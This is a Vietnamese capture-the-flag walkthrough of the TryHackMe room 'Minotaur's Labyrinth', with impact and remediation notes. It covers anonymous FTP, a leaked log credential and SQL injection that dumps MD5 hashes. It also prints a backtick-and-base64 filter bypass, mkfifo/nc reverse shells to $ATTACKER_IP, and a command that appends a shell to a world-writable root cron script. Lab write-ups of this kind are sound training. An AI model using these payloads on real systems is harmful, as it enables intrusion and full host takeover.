@@ -1,0 +1,247 @@
+---
+title: "Minotaur's Labyrinth"
+description: 'FTP ẩn danh và một dòng log lộ thông tin đăng nhập web; SQL injection dump hash MD5, một bước bypass bộ lọc command injection thả reverse shell, và một script cron chạy bằng root nhưng world-writable khép lại boot2root.'
+date: 2026-07-28
+platform: tryhackme
+room: "Minotaur's Labyrinth"
+roomUrl: 'https://tryhackme.com/room/labyrinth8llv'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'web'
+  - 'sql-injection'
+  - 'password-cracking'
+  - 'md5'
+  - 'command-injection'
+  - 'scheduled-tasks'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'sql injection'
+  - 'weak cryptographic hash'
+  - 'insecure command execution'
+  - 'writable scheduled task'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Minotaur's Labyrinth — FTP Ẩn Danh, Một Dòng Log Rò Rỉ, SQLi, Và Một Cron Root World-Writable**
+
+_Một walkthrough cho phòng boot2root "Minotaur's Labyrinth" trên TryHackMe. FTP ẩn danh làm lộ flag đầu tiên cùng hai gợi ý mang màu sắc Minotaur; một file log web ai cũng đọc được làm lộ mật khẩu của một người dùng; một ô tìm kiếm dính SQL injection dump ra các hash mật khẩu MD5; một bước bypass bộ lọc command injection trên trang "Secret Stuff" thả reverse shell lấy user flag; và một script cron chạy bằng root nhưng world-writable ("he likes to keep things on a timer... literally") cho ta quyền root._
+
+> Flag, mật khẩu đã crack và IP máy tấn công đều được che. Minotaur's Labyrinth là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu huấn luyện được phép. Giá trị flag hiển thị theo đúng định dạng của phòng với `<redacted>`; nửa plaintext của bất kỳ cặp credential nào đều được giữ kín.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**FTP ẩn danh** → flag đầu tiên + gợi ý _"he likes to keep things on a timer... literally"_ → **gobuster** tìm ra `/logs`, nơi một dòng log làm lộ mật khẩu web của Daedalus → đăng nhập, gặp ô tìm kiếm Person/Creature **dính SQL injection** → dump bảng users, **crack hash MD5** (`M!n0taur:<redacted>`) → công cụ echo của trang "Secret Stuff" lọc gần hết metacharacter, nhưng **dấu backtick lọt qua** → bọc reverse shell bash bằng base64 để né bộ lọc → shell với quyền `daemon`, lấy **user flag** → `pspy` cho thấy một **cron của root** chạy `/timers/timer.sh`, file này **world-writable (\*\***`-rwxrwxrwx`\***\*)** → ghi thêm một reverse shell → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+Quét toàn bộ cổng cho thấy một FTP server, một web app và MariaDB:
+
+```text
+PORT     STATE SERVICE  VERSION
+21/tcp   open  ftp      ProFTPD            # anonymous login allowed
+22/tcp   open  ssh      OpenSSH 8.2p1 Ubuntu
+80/tcp   open  http     Apache 2.4.48 (Unix) PHP/8.0.7   # http-title: Login
+443/tcp  open  ssl/http Apache 2.4.48 (Unix)
+3306/tcp open  mysql    MariaDB 10.3.24 or later (unauthorized)
+```
+
+Kết quả script của nmap đánh dấu `ftp-anon: Anonymous FTP login allowed` — luôn là sợi chỉ đầu tiên cần kéo.
+
+### **Bước 1 — FTP ẩn danh: flag đầu tiên và hai gợi ý**
+
+Đăng nhập bằng `anonymous` và đi hết cây thư mục. `pub/` chứa `message.txt` và một thư mục ẩn `.secret/`:
+
+```text
+ftp -A $IP
+# Name: anonymous
+ftp> ls -al pub
+# drwxr-xr-x  .secret
+# -rw-r--r--  message.txt
+ftp> cd pub/.secret
+# -rw-r--r--  flag.txt
+# -rw-r--r--  keep_in_mind.txt
+```
+
+Các file cho ta FTP flag và, quan trọng hơn, hai gợi ý mang tính nhập vai:
+
+```text
+flag.txt            -> fl4g{<redacted>}
+message.txt         -> "Daedalus is a clumsy person, he forgets a lot of things
+                        around the labyrinth, have a look around..." -- Minotaur
+keep_in_mind.txt    -> "...he likes to keep things on a timer ... literally"
+```
+
+Cái tên `Daedalus` (một người dùng) và gợi ý "timer" đều phát huy tác dụng về sau — hãy ghi nhớ.
+
+### **Bước 2 — Liệt kê web: một mật khẩu nằm trong log**
+
+Trang trên cổng 80 là một trang đăng nhập. Dò thư mục lộ ra một API, một thư mục logs và phpMyAdmin:
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt -t 100 --exclude-length=3562
+# api/         (301)
+# logs/        (301)
+# phpmyadmin   (403)
+# css/ imgs/ js/
+```
+
+Truy cập `/logs` để lộ một file log của ứng dụng, và một dòng làm lộ thông tin đăng nhập web của Daedalus ở dạng cleartext — đúng như gợi ý "Daedalus hậu đậu hay quên đồ" được hiện thực hóa:
+
+```text
+/logs  ->  ... user=Daedalus  pass=<redacted>   (lấy được từ file log bị phơi bày)
+```
+
+Ta đăng nhập vào web app bằng thông tin đó.
+
+### **Bước 3 — SQL injection dump các hash mật khẩu**
+
+Bên trong là một ô tìm kiếm truy vấn "People or Creatures". Một payload SQL injection kinh điển trả về toàn bộ danh sách người dùng **cùng các hash mật khẩu** — tham số tìm kiếm được ghép thẳng vào câu truy vấn:
+
+```text
+# ví dụ:  Minotaur' OR '1'='1    ->  dump mọi dòng user, kèm hash mật khẩu
+```
+
+Các hash dump ra dài 32 ký tự hex; `hash-identifier` nhận diện là MD5:
+
+```text
+HASH: 1765db9457f496a39859209ee81fbda4
+[+] MD5
+```
+
+<Callout type="insight">
+
+Ứng dụng lưu mật khẩu dưới dạng **MD5 trần** — không salt, không KDF chậm. MD5 không salt coi như có thể đảo ngược bằng wordlist (và rainbow table), nên dump bảng hash cũng chẳng khác gì dump plaintext. Một SQLi chạm tới cột mật khẩu hash yếu chính là một vụ rò rỉ credential toàn diện.
+
+</Callout>
+
+### **Bước 4 — Crack hash, đăng nhập, flag thứ hai**
+
+Đưa các hash vào tool crack; tài khoản Minotaur gãy ngay lập tức:
+
+```text
+# hashcat -m 0 dumped_hashes.txt rockyou.txt   (hoặc tra MD5 online)
+# -> M!n0taur:<redacted>
+```
+
+Đăng nhập lại vào web app bằng `M!n0taur` mở khóa một khu vực mới và **flag thứ hai**.
+
+### **Bước 5 — Bypass bộ lọc command injection → reverse shell (user flag)**
+
+Trang "Secret Stuff" vừa mở khóa là một công cụ _echo_: nhập gì thì nó in lại nấy. Một blocklist chặn hầu hết lệnh và metacharacter với thông báo:
+
+```text
+You really think this is gonna be possible i fixed this @Deadalus -_- !!!?
+```
+
+Nhưng có một ký tự quan trọng **không** bị lọc — dấu backtick. Bọc một lệnh trong backtick là nó được thực thi. Đọc mã nguồn trình xử lý (`echo.php`) xác nhận chính xác bộ lọc chặn những ký tự nào, nên ta né chúng:
+
+```text
+`cat echo.php`      # xem bộ lọc, rồi dựng payload mà nó không chặn
+```
+
+Vì bộ lọc cũng mắc ở một vài ký tự trong reverse shell thô, ta **mã hóa base64** payload rồi giải mã phía server (chèn thêm khoảng trắng vào lệnh để chuỗi base64 không có `=` ở cuối, một ký tự bị chặn khác):
+
+```text
+# payload plaintext (được giải mã phía server):
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $ATTACKER_IP 4444 >/tmp/f
+
+# gửi đi dưới dạng:
+`echo <base64-of-the-above> | base64 -d | bash`
+```
+
+Bật listener, gửi payload, và bắt shell với quyền `daemon`:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+# $ whoami  -> daemon
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+User flag nằm trong home của một người dùng khác:
+
+```text
+cat /home/user/flag.txt
+# fla9{<redacted>}
+```
+
+### **Bước 6 — Leo thang đặc quyền: một cron của root world-writable**
+
+Gợi ý trong `keep_in_mind.txt` — _"keep things on a timer... literally"_ — chỉ thẳng vào cron. `pspy` theo dõi hoạt động tiến trình và bắt được root chạy một script timer mỗi phút:
+
+```text
+./pspy64
+# CMD: UID=0  PID=...  /usr/sbin/CRON -f
+# CMD: UID=0  PID=...  /bin/sh -c /timers/timer.sh
+```
+
+Script này thuộc sở hữu của root nhưng **world-writable**:
+
+```text
+ls -al /timers/timer.sh
+# -rwxrwxrwx 1 root root ... /timers/timer.sh
+```
+
+Vì ta ghi được vào một file mà root thực thi theo timer, ta ghi thêm một reverse shell thứ hai (dùng `echo`, vì `vim`/`nano` không dùng được trong shell này):
+
+```text
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $ATTACKER_IP 4445 >/tmp/f' >> /timers/timer.sh
+```
+
+Trong vòng một phút, cron chạy và kết nối ngược về với quyền root:
+
+```text
+nc -lvnp 4445
+# connect from 10.x.x.x
+# whoami -> root
+cat /root/da_king_flek.txt
+# fL4G{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — chiếm toàn bộ host (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* Chuỗi tấn công từ xa và kết thúc ở quyền root:
+
+- **FTP ẩn danh + lộ log** làm lộ một credential web hợp lệ mà không cần xác thực.
+- **SQL injection** trên một kho mật khẩu **yếu (MD5 không salt)** rút ra và đảo ngược mật khẩu của mọi người dùng.
+- **Command injection** phía sau một blocklist thiếu sót cho ta thực thi mã từ xa với quyền `daemon`.
+- Một **script cron root world-writable** nâng điều đó lên full root, từ đó toàn bộ dữ liệu và host đều bị chiếm.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Siết FTP và webroot.** Tắt FTP ẩn danh (hoặc giới hạn nó vào một đường dẫn không nhạy cảm), và đừng bao giờ phục vụ log ứng dụng từ một thư mục `/logs` truy cập được qua web.
+2. **Tham số hóa truy vấn.** Dùng prepared statement/bound parameter cho tính năng tìm kiếm để đầu vào người dùng không thể làm thay đổi câu SQL.
+3. **Hash mật khẩu đúng cách.** Thay MD5 trần bằng bcrypt/argon2; một hash bị lộ không được phép bằng một mật khẩu bị lộ.
+4. **Allow-list, đừng blocklist, khi xử lý lệnh** — tốt hơn nữa là đừng shell out trên đầu vào người dùng. Bộ lọc `echo.php` bỏ sót backtick và base64; một allow-list các giá trị mong đợi loại bỏ cả lớp lỗi này.
+5. **Sửa quyền file cron.** Các script chạy bằng root như `/timers/timer.sh` phải thuộc sở hữu root và chỉ root ghi được (`chmod 700`/`744`).
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Gợi ý chính là tấm bản đồ.** "Daedalus hậu đậu hay quên" = một credential rò rỉ trong log; "keep things on a timer" = một cron job. Phòng tự kể lại con đường tấn công của chính nó.
+- **MD5 không salt + SQLi = chiếm tài khoản tức thì.** Cột hash chính là cột mật khẩu.
+- **Blocklist luôn hở.** Chỉ một metacharacter bị bỏ sót (dấu backtick) cộng với mã hóa base64 là đánh bại một bộ lọc "đã fix". Hãy allow-list.
+- **Cron root world-writable là thua trắng.** `pspy` + một lệnh `ls -al` nhanh trên script được lên lịch là một bước kiểm tra privesc chuẩn mực, giá trị cao.
+
+Cảm ơn bạn đã đọc. Minotaur's Labyrinth là một boot2root gọn gàng: mỗi khúc quanh của mê cung đều được chính các gợi ý chỉ đường, từ FTP ẩn danh cho tới một chiếc timer chạy bằng quyền root.
